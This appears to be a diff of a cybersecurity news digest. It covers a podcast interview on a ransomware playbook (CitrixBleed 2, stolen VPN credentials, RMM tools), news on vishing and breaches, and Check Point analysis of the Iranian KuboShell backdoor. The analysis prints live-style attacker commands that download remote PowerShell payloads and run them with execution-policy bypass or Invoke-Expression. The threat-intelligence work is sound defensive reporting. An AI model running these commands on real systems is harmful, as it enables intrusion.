-Ismael Valenzuela: Yeah. Let’s do that. So, essentially, as we report here, there’s, like, two different front doors. We have the CitrixBleed 2, which is a pre-authenticated memory disclosure in the Citrix NetScaler appliances. Essentially, they can pull the session material straight off the appliance memory, hijack a session that is legitimate, and then just, like, walk past the multifactor authentication, getting through the front door. The other one is VPN, right, stealing VPN credentials, valid credentials. So just stealing somebody’s keys, right? Just logging in. And how they get these credentials, typically through info stealers, initial access brokers, credential stuffing, things like that.
-
-Dave Bittner: One of the things that caught my eye in the research was that you all pointed out that the VPN activity was coming from VPS hosting providers, instead of residential broadband connections. What stands out about that for you?
-
-Ismael Valenzuela: Yeah. That’s a very interesting detection detail that I love here. In the VPN logs, you could see how the session’s original client IP was a normal residential broadband address, which is becoming more and more common, but then the attacker’s traffic was coming from a VPS hosting provider. So that’s a mismatch, right? The user who logged in from, you know, a couch in their living room, they’re suddenly operating from a data center. That’s a signal that if you’re tracking this, if you can correlate these signals, defenders can hunt for this.
-
-Dave Bittner: You know, another one of the themes that runs through the report is that the attackers are using legitimate IT tools instead of custom malware, and that’s been very effective for them.
-
-Ismael Valenzuela: Absolutely. This is also an interesting misconception. Sometimes we think that these ransomware groups, they’re super uber sophisticated and they use, like, very sophisticated malware, but in this case, it’s actually the country, and that’s what makes them successful. They move laterally once they’re in through RDP and PsExec, which, as we know, they’re tools that every sysadmin use. They install legitimate, commercially available remote management software like ScreenConnect, Zoho Assist, MeshAgent. So they’re not really breaking through the front door. They’re just, like, stealing the key, walking during business hours in a contractor’s uniform, and then just doing the things that contractors do, which may mimic what you’re doing on a regular basis inside of your organization.
-
-Dave Bittner: Yeah. The report describes what -- looks to me like it’s practically a playbook, from the suspicious VPN access all the way to the ransomware deployment. Can we go through that sequence together?
-
-Ismael Valenzuela: Yes. So the playbook, as we mentioned, right, in this case, has, like, different points of entry, and that shows resiliency. Attackers will choose from a variety of ways to break in, whether it’s through a vulnerability or just stealing the keys with legitimate credentials. Once they’re in, they’re going to be using all of these tools. I would highlight that one of the things to watch for is the use of remote management monitoring tools, especially those that are not common in your environment. The fact that they may use these tools, it’s very -- it can be noisy if you know what you have. And then I’ll show you -- I’ll walk you through a very interesting example. Once they’re in, they’re going to go after domain controllers, hypervisors, NAS devices as well for backups. For example, in the report, we talk about this Synology NAS, and that’s a very interesting one, because once they were -- the attacker was in, they used a valid domain account that they compromised. Then they created their own local administrator account on the device, and they granted themselves every single permission to use SMB, FTP. Now they transfer their tools over FTP, SSH. They escalated to root, and then they started setting up Cloudflare Tunnels to exfiltrate the data. Now, interestingly, this didn’t work for them. As I usually say, when something doesn’t work, attackers don’t go to a corner and cry, right? What they do is they pivot. They just try something else. And that’s what they did here. They set up SSH forwarding, they pivoted to an authenticated HTTP proxy, and they just essentially created a separate route, one that the organization may have not been monitoring. So, that shows, again, resiliency. Sure, they have a script, but, you know, I love sports, so I like to also use this analogy. It’s like a well-rehearsed playbook from a sports team, right? I love football. We call it soccer here, but let’s say that, you know, that’s what they do. They play -- they look at the different things that could happen during the game. They rehearse it, they have a plan, and they’re going to follow the plan. [ Music ]
-
-Dave Bittner: We’ll be right back. [ Music ] Now, is my perception correct here that this group spends a good amount of time moving laterally throughout systems before they ever launch the ransomware?
-
-Ismael Valenzuela: Yes. And this malware also has the capability of -- destructive capabilities, so they have a wiper. So they do have a lot of, let’s say, options that they can use. But yes, they move fast. They go to the things that matter the most. For example, we talk about the threat actor copying the ntds.dit, which may be some of the most technical -- the audience will recognize this -- is the Active Directory database that has, you know, every single master key for the company and the domain controllers. And within one minute, that file was zipped on the desktop, ready to go. Within one hour, the encryption was running across the environment. So once the attackers have all the data exfiltrated, sometimes they would encrypt; other times they may not encrypt. But the final act is at machine speed.
-
-Dave Bittner: Well, credential theft was a big part of these intrusions. What kinds of credentials did they seem to be after here?
-
-Ismael Valenzuela: Anything that would give them the keys, right, to the front door, or once they’re inside, the keys to other systems. For example, we talked about VPN credentials, but also once they’re on the network, if they get access to domain credentials, they can move into hypervisors. Many times, these are part of the domain, the corporate domain. They may move to these NAS devices. They’re seeking impact, so they’re going to go after what I call the crown jewels, right? These systems that are critical, maybe tier zero for the organization. We see a lot of, like, browser passwords being exfiltrated as well, being maybe one of the biggest gaps for the enterprise. So they definitely have different options.
-
-Dave Bittner: You know, one of the most interesting conclusions that you all shared is that no single behavior is especially unique. It’s this combination that matters. Can you unpack that for us?
-
-Ismael Valenzuela: Yeah. That’s correct. If we think about it, before the malware, the ransomware encryptor detonates, there’s a lot of other activity that is not necessarily malicious. It could be legitimate. They’re just mimicking the same activity that a sysadmin would do. So if you take any of these actions in isolation, they’re not really malicious. Like, okay, somebody’s listing the contents of an Active Directory group. Is that good or bad? Well, we don’t know. What’s the context, right? Somebody’s using RDP to move laterally. That’s the same thing that your sysadmins use. But when you put everything into context, for example, is this happening during business hours, or who is the user doing this? Now, all of a sudden, there is a user in the HR department that is doing all of this activity. That’s not normal, right? Or we never use -- I don’t know -- ScreenConnect. We don’t use these other types of legitimate tools. So when you see all of these together as a pattern -- the pattern emerges, like, very, very clearly, but that relies on knowing what normal looks like, having, you know, an inventory of what’s approved to be able to alert on anything else. And that’s where a lot of the organizations maybe fail. They don’t really know what normal looks like.
-
-Dave Bittner: Yeah. That’s an interesting insight. Where do you suppose organizations have the best opportunity to interrupt this attack before that ransomware is deployed?
-
-Ismael Valenzuela: That’s a great question. And I love to see these in phases. I’m a big fan of -- we’ve been talking about defense in depth for a long time. I always say that defense in depth is not out of style, right? It’s just that you have -- it’s not enough. You have to complement it with detection in depth and response in depth. That all makes part of what I call a defensible security architecture, right? Zero trust principles. Essentially the same thing. So that starts with the way you design your architecture. If you don’t have segmentation in place, if you don’t have least privilege, if you don’t rehearse these types of behaviors before you go through a scenario like this, if you don’t know where your risks are within your organization, it’s going to be very difficult for you to detect this. So the first step would be doing an assessment of your organization and looking at where you can implement these controls that will slow down the attack. And when you slow down the attacker, because you have more choke points, you have more inspection, you make it more difficult, you build tripwires. Put tripwires, security cameras, security sensors, so to speak, around your infrastructure that can improve the chances, increase the chances of you detecting this activity.
-
-Dave Bittner: I’m curious, you know, based on everything you’ve observed here, do you think this style of attack, which is relying on legitimate administrative tools, is this becoming the new normal for ransomware operators?
-
-Ismael Valenzuela: Well, it’s -- I think we have a good variety of different tactics and playbooks, but same thing I said before, same way that I said that attackers don’t cry in a corner when things don’t work. Attackers, I always say they’re lazy. If something works, why would they pivot? Why would they change? So the most interesting thing about this playbook is it’s not that it’s something like super uber sophisticated; it’s just that they’re doing simple things that you’re not watching, you’re not looking, because, you know, you may be thinking that this is just legitimate activity. And this is nothing new. We have seen living-off-the-land techniques for a long time, but the fact that in 2026, this is still working and this is still affecting many organizations out there should be, like, you know, like a wake-up call.
-
-Dave Bittner: What’s the take-home for you? For folks who read this research, what do you hope they take away from it?
-
-Ismael Valenzuela: The takeaway would be, you know, stop treating these intrusions like something you can fix with one single -- with a silver bullet. Stop looking for one single bad indicator to just, like, start the response. You have to focus on, first, building a defensible, secure architecture and a defensible security monitoring program, and at the same time, focusing on knowing what normal looks like in your environment. It’s the boring stuff. This is, to be honest, this is the boring thing about security. It’s the day-to-day operations. It’s the limiting of the privileges, the continuous daily monitoring of things that can help you to pull that thread and find out something early in the attack chain. And remember, it’s not just about preventing all bad things from happening; it’s detecting this, like a type of malicious activity, early in the attack chain so you can save yourself from having, you know, to deal with this type of incident response. [ Music ]
-
-Dave Bittner: Our thanks to Ismael Valenzuela from Arctic Wolf for joining us. We’ll have a link to their research in our show notes. And that’s Research Saturday, brought to you by N2K CyberWire. We’d love to know what you think of this podcast. Your feedback ensures we deliver the insights that keep you a step ahead in the rapidly changing world of cybersecurity. If you like our show, please share a rating and review in your favorite podcast app. Please also fill out the survey in the show notes or send an email to cyberwire@n2k.com. This episode was produced by Liz Stokes. We’re mixed by Elliot Peltzman and Trey Hester. Our executive producer is Jennifer Eiben. Peter Kilpe is our publisher. And I’m Dave Bittner. Thanks for listening. We’ll see you back here next time. [ Music ]
-
 ### [UK Welfare and Pension Services Taken Offline Following Cyber Incident](https://www.infosecurity-magazine.com/news/uk-welfare-services-offline/)
 2026-11-27 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -41034,28 +41050,6 @@ On November 21, it was reported that the HBHC group published the stolen data on
 HBHC is an emerging cybercriminal group, with its first victim published on November 19 on its data leak site.
 
 The FIFA incident comes a few days after Spain’s top professional football league LaLiga revealed a data breach which resulted in the compromise of fans’ personal data.
-
-### [Ransomware Attacks Spike 23% in October with Recovery Taking Weeks](https://news.google.com/rss/articles/CBMihgFBVV95cUxPNnRfenpseEhzb3lQa19FOThBLXlZclpfcS1qZnp1YjJHeUV6d2tiNFpvZnJnWkFUWFpYQkRUOUkzLWVIWW1KLWpQN2pRWlpPNno2eFRreldrUm9WaVVfZFRMdFhaYjhOdW5CXzRqanBHTk1lSlBRUGw3Q1hMQkRfQ1kyTVBJZw?oc=5)
-2026-11-27 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
-### [Taking the bait out of phishing.](https://thecyberwire.com/podcasts/only-malware-in-the-building/29/notes)
-2026-11-27 · CyberWire Daily
-Evidence: press · single source · full text
-
-> While we take a short break for the holiday, please enjoy this encore episode of Only Malware in the Building
-
-While we take a short break for the holiday, please enjoy this encore episode of Only Malware in the Building.
-
-Welcome in! You’ve entered, Only Malware in the Building. Join us each month to sip tea and solve mysteries about today’s most interesting threats. Your host is ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Selena Larson⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Proofpoint⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ intelligence analyst and host of their podcast ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠DISCARDED⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠. Inspired by the residents of a building in New York’s exclusive upper west side, Selena is joined by her co-hosts ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K Networks⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Dave Bittner⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ and ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Keith Mularski⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠, former FBI cybercrime investigator and now Chief Global Ambassador at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Qintel⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
-Being a security researcher is a bit like being a detective: you gather clues, analyze the evidence, and consult the experts to solve the cyber puzzle. This month our hosts dive into the growing Chinese-speaking cybercrime ecosystem and the rise of threat actors behind large-scale credential phishing operations. They explore a major disruption targeting Chinese-language phishing kits CoGUI, CoAceV, and CoFish_Ws, which have fueled hundreds of millions of malicious messages, particularly targeting Japanese organizations, and examine what the takedown could mean for the broader cybercrime landscape.
-
-Sources:
-
-⁠Disruption Targets Major Chinese-Language Phishing Kits with Japanese Focus
-
-Learn more about your ad choices. Visit megaphone.fm/adchoices
 
 ### [Risky Bulletin: Hackers breach Erlang and Elixir package manager](https://risky.biz/RBNEWS639/)
 2026-11-27 · Risky Business News
@@ -41352,54 +41346,6 @@ Timelines vary by scope, but since most strategic intelligence is made-to-order 
 How can Recorded Future help produce strategic threat intelligence?
 
 Recorded Future’s Cyber Ops solution, powered by the Intelligence Graph®, automatically indexes and translates open-source intelligence at scale, giving analysts the bandwidth to focus on high-level analysis instead of manual data gathering.
-
-### [A spy system's blind spot.](https://www.thecyberwire.com/podcasts/daily-podcast/2685/notes)
-2026-11-25 · CyberWire Daily
-Evidence: press · single source · full text
-
-> Microsoft launches "Code Red" effort to overhaul outage response protocols
-
-US intelligence agencies sustain breach of unclassified information. Microsoft launches "Code Red" effort to overhaul outage response protocols. CISA flags three actively exploited web flaws. UK warns of a surge in AI-assisted cyberattacks. Attackers target unpatched Check Point servers. Suspected ransomware attack disrupts cancer care in Guadeloupe. Huawei convicted in U.S. trade secrets and fraud case. Europe weighs €50 billion sovereign tech fund. Jeanette Manfra of Google Cloud on how AI is expanding security workloads faster than organizations can prioritize risks. And, coming soon to a TV about you.
-
-Remember to leave us a 5-star rating and review in your favorite podcast app.
-
-Miss an episode? Sign-up for our daily intelligence roundup, Daily Briefing, and you’ll never miss a beat. And be sure to follow CyberWire Daily on LinkedIn.
-
-CyberWire Guest
-
-Our guest today is Jeanette Manfra, VP of Global Risk and Compliance at Google Cloud, discussing how AI is expanding the security team’s workload faster than most organizations can decide what to fix first.
-
-Selected Reading
-
-U.S. Spy Agencies Suffer Breach of Some Unclassified Information (The New York Times)
-
-Microsoft declares 'Code Red' after historic outage, internal memos show (Reuters)
-
-U.S. CISA adds Drupal Core, Idunno AntiCsrf, and Optimizely Web Experimentation flaws to its Known Exploited Vulnerabilities catalog (SecurityAffairs)
-
-UK cyber agency, threat companies tracking rise in AI-assisted hacks (CyberScoop)
-
-Hackers compromise Check Point Servers in 22 organizations (BleepingComputer)
-
-Suspected ransomware attack disrupts cancer treatments, surgeries at Guadeloupe hospital (The Record)
-
-US court convicts Huawei of theft: A history of Chinese firm’s global woes (Al Jazeera)
-
-Europe plans €50 billion sovereign tech equity fund to boost quantum technology (Reuters)
-
-Google Wants To Make a 24/7 AI TV Channel. You’ll Be the Main Character (404 Media)
-
-Share your feedback.
-
-What do you think about CyberWire Daily? Please take a few minutes to share your thoughts with us by completing our brief listener survey. Thank you for helping us continue to improve our show.
-
-Want to hear your company in the show?
-
-N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at sponsor.thecyberwire.com.
-
-The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
-
-Learn more about your ad choices. Visit megaphone.fm/adchoices
 
 ### [Oh, is it Thanksgiving? I hadn’t noticed!](https://blog.talosintelligence.com/oh-is-it-thanksgiving-i-hadnt-noticed/)
 2026-11-25 · Talos Intelligence · Cisco Security
@@ -41867,16 +41813,16 @@ Advance-fee scams, where victims pay an upfront fee or deposit for goods or serv
 2026-11-25 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
-### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
-2026-11-25 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
 ### [9Questions — Michael Crean, SonicWall — How freaked out should PE and portcos be about cyberattacks?](https://news.google.com/rss/articles/CBMifkFVX3lxTE9oNzdlQU9qRDFZbDFSM1Z4WE5GRHFjdzdid1gxeTVQNER4cE5PNHZmMUlnNU1DeWxGalBpY0tMbVUwanpHWlhKbFpRQWZoZWJtTmlTVEdwU2ZQdlpvUjZWV2FHekhaby1VdTREWXZBOHE2Wjd6ZnozdHdKdEMwdw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
 ### [Fake Minecraft Mod Steals Players' Session Tokens and Deploys Python Infostealer](https://news.google.com/rss/articles/CBMiYEFVX3lxTE12ZzcyZnJrbG9aei1YcEl6YU9NMkZKVXRoOC1ZQkFDTjQ0S0hvSHJ2Qy00cE5WWDRieEUyaEc1VFVZZ25qYXFSYlRnMW11SkRnUmZvMFNTbGpfTmJPeXU1MdIBZkFVX3lxTE5aUDlfeWZWV3NoV0hoemEwal95OGMzVFlFWjFkbjRHWjBTbGkzMXRSTzRpWVJET1J5My04NlVldEdDVzFRQkpzZV91dDZiMk9oR1l0U3A0b1ZXQUE5cUp4NWNhbUJRZw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
+2026-11-25 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [Risky Bulletin: Hackers breach CIA OSINT system](https://risky.biz/RBNEWS638/)
@@ -42030,1034 +41976,6 @@ You can submit a question to Security Now at the GRC Feedback Page.
 For 16kbps versions, transcripts, and notes (including fixes), visit Steve's site: grc.com, also the home of the best disk maintenance and recovery utility ever written Spinrite 6.
 
 Join Club TWiT for Ad-Free Podcasts! Support what you love and get ad-free audio and video feeds, a members-only Discord, and exclusive content. Join today: https://twit.tv/clubtwit
-
-### [All hands on hack.](https://www.thecyberwire.com/podcasts/daily-podcast/2684/notes)
-2026-11-24 · CyberWire Daily
-Evidence: press · single source · full text
-
-> investigates Iran link to cyberattacks on cargo ships
-
-U.S. investigates Iran link to cyberattacks on cargo ships. ShinyHunters may be back under a new name. Lawmakers propose a cyber incident review board at CISA. White House taps Kirsten Davies for national cyber director. UK watchdog warns AI agents may cross into financial regulation. KEPCO breach exposes data on 1.5 million people. Billions of credentials left exposed online. Kosovo cybercrime suspect extradited to the U.S. AI agents open a new attack path through trusted instructions. Thales’ Nadav Avital shares what happens when AI follows instructions from an attacker instead of its user. And, brake-ing and entering.
-
-Remember to leave us a 5-star rating and review in your favorite podcast app.
-
-Miss an episode? Sign-up for our daily intelligence roundup, Daily Briefing, and you’ll never miss a beat. And be sure to follow CyberWire Daily on LinkedIn.
-
-CyberWire Guest
-
-Today we are joined by Nadav Avital, AI and Application Security Field CTO from Thales, discussing what happens when an AI assistant follows instructions from an attacker instead of its user.
-
-Selected Reading
-
-U.S. Eyes Iran as Possible Culprit in Dozens of New Cyberattacks Against Ships (Wall Street Journal)
-
-Inception - possibly a ShinyHunters reboot - claims seven victims in a week (The Register)
-
-US Lawmakers Propose CISA Board to Review Major Cyber Incidents (Infosecurity Magazine)
-
-Kirsten Davies to become national cyber director nominee, Jay Clayton takes acting director job (CyberScoop)
-
-AI financial services trigger regulation warning from UK watchdog (Reuters)
-
-1.5 Million Impacted by Data Breach at South Korean Electric Company KEPCO (SecurityWeek)
-
-Database Leaks Expose 3.5 Billion Usernames, Passwords, and Documents (WIRED)
-
-Indicted Kosovo credit card theft suspect extradited to US (CyberScoop)
-
-Researchers Find a New AI Attack Path: Agent Instructions (Infosecurity Magazine)
-
-Bluetooth brakes are broken as researchers find anyone can control them (The Register)
-
-Share your feedback.
-
-What do you think about CyberWire Daily? Please take a few minutes to share your thoughts with us by completing our brief listener survey. Thank you for helping us continue to improve our show.
-
-Want to hear your company in the show?
-
-N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at sponsor.thecyberwire.com.
-
-The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
-
-Learn more about your ad choices. Visit megaphone.fm/adchoices
-
-### [New Inception Extortion Brand Tied to SSO Vishing Campaign](https://www.infosecurity-magazine.com/news/inception-extortion-sso-vishing/)
-2026-11-24 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> ReversingLabs found the lure sites were web-only and used legal-themed lookalike domains, so the campaign never had to pass through email filters
-
-Okta and ReversingLabs have linked a new data-extortion brand called Inception to a voice phishing campaign that targeted single sign-on (SSO) credentials and used stolen access to take data.
-
-Okta Threat Intelligence researchers Moussa Diallo and Katie Nickels and ReversingLabs researcher Robert Simmons detailed the activity in separate reports published November 23.
-
-Okta's report focused on the operators behind the campaign, while ReversingLabs' analysis mapped the infrastructure that tied it to Inception.
-
-A Likely Rebrand After ShinyHunters Arrests
-
-Okta tracked the operators as O-UNC-053, a cluster at work since March 2026. It had previously associated the group with the ShinyHunters data leak site, where companies it had gone after were listed from March to September.
-
-Okta said it did not know precisely how the two were connected, though the link "may have involved an agreement" between the cluster and the site's operators.
-
-After two people allegedly tied to ShinyHunters were arrested in September, the gang's leak site went offline, and Okta saw no O-UNC-053 targets published on any leak site until Inception appeared on November 16. Okta found that targets appearing on Inception had been preceded by O-UNC-053 infrastructure registration.
-
-Okta said the cluster had "very likely changed their brand affiliation" but could not determine with high confidence whether O-UNC-053 operated the Inception data leak site itself or partnered with another extortion group.
-
-The company was also unable to validate whether the published data was authentic. ReversingLabs counted seven claimed victims by November 21, which it treated as unverified claims.
-
-Read more on ShinyHunters: Net Closes Around ShinyHunters with Another FBI Arrest
-
-How the Vishing Campaign Works
-
-The attacks relied on vishing, with callers posing as support staff and pressuring employees to reset passwords through fake sign-in pages. The campaign captured usernames and passwords before seeking additional multifactor authentication (MFA) factors, including one-time codes or push approvals.
-
-ReversingLabs found the lure sites were web-only and used legal-themed lookalike domains, so the campaign never had to pass through email filters. It confirmed the phishing kit itself on 21 domains and attributed 41 more to the operation at a high confidence level and four at a medium level. Most mimicked Okta sign-in pages, though the kit adapted to other identity providers.
-
-Okta noted that the kit could not get past phishing-resistant authentication. The two companies' advice included passkeys or FIDO2 security keys, checks on a caller's identity before help desks reset passwords or MFA and limiting sensitive applications to managed devices.
-
-ReversingLabs also advised checking DNS, proxy and identity logs going back to October 21 for signs of the campaign.
-
-### [Volant Manticore: Flying Under the Radar](https://research.checkpoint.com/2026/volant-manticore-flying-under-the-radar/)
-2026-11-24 · Check Point Research · Check Point
-Evidence: first-party · single source · full text
-
-> Based on our observations, we believe this is the first Iranian group to designate Cyprus as a primary espionage target, focusing on telecommunications companies, airlines, and...
-
-Key Points
-
-Check Point Research identified Volant Manticore, a previously undocumented Iranian threat group linked to Iran’s Ministry of Intelligence and Security (MOIS). Based on our observations, we believe this is the first Iranian group to designate Cyprus as a primary espionage target, focusing on telecommunications companies, airlines, and critical infrastructure.
-
-The group uses KuboShell, a new backdoor that utilizes IPFS for command-and-control (C2) functions, to deploy the Homa Framework, a post-compromise framework built on a reimplementation of MuddyWater’s MuddyC2Go client. Alongside custom malware, Volant Manticore delivers RMM tools and runs credential-harvesting campaigns.
-
-Further analysis shed light on the operators’ internal setup, including development, testing, and operational environments, both on-premise and in the cloud. We observed the group testing their tooling against antivirus products before deployment, as well as using Fortinet SSL VPN clients which suggests access to the victims’ networks via VPN.
-
-While we identified multiple links to MuddyWater, we assess that Volant Manticore likely consists of former MuddyWater operators who branched off from the group and currently operate as a separate threat cluster.
-
-Volant Manticore’s targeting priorities appear responsive to regional geopolitical developments. A recent shift toward Saudi Arabian targets, including the healthcare sector, may reflect the escalating tensions between Saudi Arabia and the Iranian-backed Houthis.
-
-Introduction
-
-Check Point Research is tracking a previously undocumented Iran-nexus threat group who we named Volant Manticore. What started in July 2026 as a single backdoor delivered to a Cyprus-based airline through a fake CV has since expanded into a broader cluster of activity that we traced back to September 2025.
-
-MuddyWater is an Iranian espionage group linked to the Ministry of Intelligence and Security (MOIS), focusing primarily on espionage and active since at least 2017. Volant Manticore shares tooling and tradecraft with MuddyWater, but their narrow regional focus, custom implants, and distinct TTPs (Tactics, Techniques, and Procedures) set it apart.
-
-Cyprus is at the center of Volant Manticore’s operations. The island’s deepening defensive and energy ties with Israel and Greece, and its role as a hub for Western military operations in the region, make it a natural target for Iranian intelligence collection. Cyprus was among the countries where we observed a rise in Iran-nexus targeting of IP cameras starting February 28, 2026, activity that may precede military strikes as well as support post-battle damage assessment. The group’s focus on the island’s telecommunications companies and airlines is consistent with Iran’s history of operational activity against individuals in Cyprus.
-
-In September 2026, coinciding with escalating hostilities between Saudi Arabia and the Iranian-backed Houthis, we observed Volant Manticore abruptly shifting their attention to Saudi Arabia and targeting healthcare organizations. This fits the MOIS’s track record of targeting hospitals and healthcare providers through cyber operations during military conflicts, in some cases attempting to disrupt their operations.
-
-In this report, we analyze the KuboShell backdoor and the Homa Framework, map Volant Manticore’s wider infrastructure, and analyze an earlier campaign against a likely Cypriot government target. We also cover the group’s recent turn toward Saudi Arabia and present evidence for our attribution.
-
-Figure 1 – Volant Manticore activity timeline.
-
-Delivery Method: Meet Athena Marinou
-
-Our investigation started when we identified on Virus Total a fake CV belonging to “Athena Marinou”, an AI-generated travel and tourism professional based in Cyprus. The file invites the reader to download the full CV from a legitimate jobs and recruitment website, but the hyperlink behind that text actually points to an archive hosted at Catbox, which delivers the KuboShell Backdoor to the victim’s system. We assess this phishing attempt was aimed at a Cyprus-based airline whose business centers on flights between Cyprus and Israel.
-
-Figure 2 – The fake CV used as a lure.
-
-In late September this year, Volant Manticore launched a phishing campaign against Saudi targets, delivering KuboShell through an archive named AI_Healthcare_Seminar.zip. Similar to the initial sample we identified, this variant also masqueraded as PDF-related software.
-
-We also identified a related archive, Ai_Healthcare_Seminar_Online.zip, which we assess targeted the same organization. Instead of KuboShell, it contains an N-able RMM executable. The email account associated with the sample belongs to a private hospital in Saudi Arabia, and was likely compromised using leaked credentials. Together with the different healthcare-themed lure names we observed, this suggests Volant Manticore specifically targeted the Saudi healthcare sector.
-
-KuboShell – IPFS as a Command-and-Control Channel
-
-KuboShell is a 64-bit Windows backdoor that uses the InterPlanetary File System (IPFS) for command-and-control (C2) communication. IPFS is a peer-to-peer file-sharing network that identifies each file by its content hash instead of its location. Because files remain available only while some node stores(“pins”) them, KuboShell relies on Pinata, a commercial pinning service that provides an API for uploading and retrieving files on IPFS. Kubo, referenced in the backdoor’s PDB path, is the original implementation of IPFS.
-
-On startup, KuboShell checks whether it has administrator privileges. If not, it tries to relaunch itself with higher privileges, which triggers a User Account Control (UAC) prompt.
-
-KuboShell retrieves the MAC address of the machine’s first network adapter and uses it as a unique identifier for each victim. It then registers the host by uploading a file containing hi, saved to C:\Users\Public\<MAC>.log, using a hard-coded Pinata access token.
-
-After it’s registered, KuboShell checks Pinata for a command file named <MAC>.txt. If this file exists, KuboShell looks up the file’s IPFS identifier and downloads its contents through Pinata’s public gateway.
-
-The downloaded text is passed to PowerShell in a hidden window. After execution completes, KuboShell attempts to upload C:\Users\Public\<MAC>re.txt, where the command is expected to write its results. KuboShell does not capture the output itself, so results are returned only if the received command writes them to that file. KuboShell then checks for a new command every 60 seconds.
-
-Whacking the Piñata
-
-We analyzed the historical commands issued by the operator and the command output across a time period spanning from May to October 2026, including operator testing conducted during the two months before the first observed phishing attempt.
-
-Based on the operator commands, KuboShell appears to serve as an initial foothold for executing basic reconnaissance commands, particularly quser, whoami, and ipconfig, before downloading and executing a more capable backdoor through a multi-stage PowerShell and JavaScript execution chain. KuboShell therefore appears to function as a “guardrail”, allowing the operators to assess the compromised environment before deploying the final payload, consistent with phishing-based initial access.
-
-In addition to reconnaissance and commands used to retrieve the next stage, the command history includes:
-
-list payload persist Get-Variable route print net group "domain admins" /domain nslookup -q=srv _kerberos._tcp ping 10.40.0.174 -n 2 -a netstat -nat Invoke-WebRequest -Uri 'hxxps://remote.medochomie[.]com/api/ClientDownloads/WindowsInstaller/0f3db892-22d4-4479-a7ec-e54a375bd19c' -OutFile "${env:TEMP}\Install-Remotely.ps1" -UseBasicParsing; Start-Process -FilePath 'powershell.exe' -ArgumentList ("-executionpolicy", "bypass", "-f", "${env:TEMP}\Install-Remotely.ps1") -Verb RunAs;
-
-Right Commands, Wrong Console
-
-The operators sent list, persist, and payload commands to KuboShell, though none of them is a valid PowerShell command. These apparent “mistakes” suggest the operators entered built-in framework commands into the wrong console, which is consistent with the theory that the operators used a modular framework layered on top of the relatively simple JavaScript backdoor that acts as the final stage of this infection chain. As we discuss later in this section, the JavaScript backdoor exhibits links to MuddyWater tooling. Notably, all three commands sent by the operators are known commands in MuddyWater’s dedicated C2 frameworks, such as PhonyC2. This further supports the idea that the backdoor functions as the core module executor within a broader framework – which Check Point Research tracks as the Homa Framework.
-
-Post-Compromise Payloads – The Homa Framework
-
-From the operator commands, we were able to identify the next-stage payloads. We call this multi-stage post-compromise framework the Homa Framework.
-
-Figure 3 – KuboShell infection chain and the Homa Framework stages.
-
-Stage 1 – PowerShell Stager
-
-The first stage is a simple PowerShell command that requests a payload from a hard-coded IP address, 185.205.187[.]109:8000, using a unique URI path assigned to each new client. It then reads the response and executes it in memory.
-
-$uri ="http://185.205.187[.]109:8000/{UID}";$response = Invoke-WebRequest -Uri $uri -Method GET -ErrorAction Stop; Invoke-Expression $response.Content
-
-To bypass static analysis and evade signature-based detection, the operators appear to have experimented with different techniques to hide command execution, such as extracting character slices from system paths or default PowerShell preference variables like SpecialFolders[‘AllUsersStartUp’]and $PSSessionConfigurationName, to dynamically build execution triggers such as iex.
-
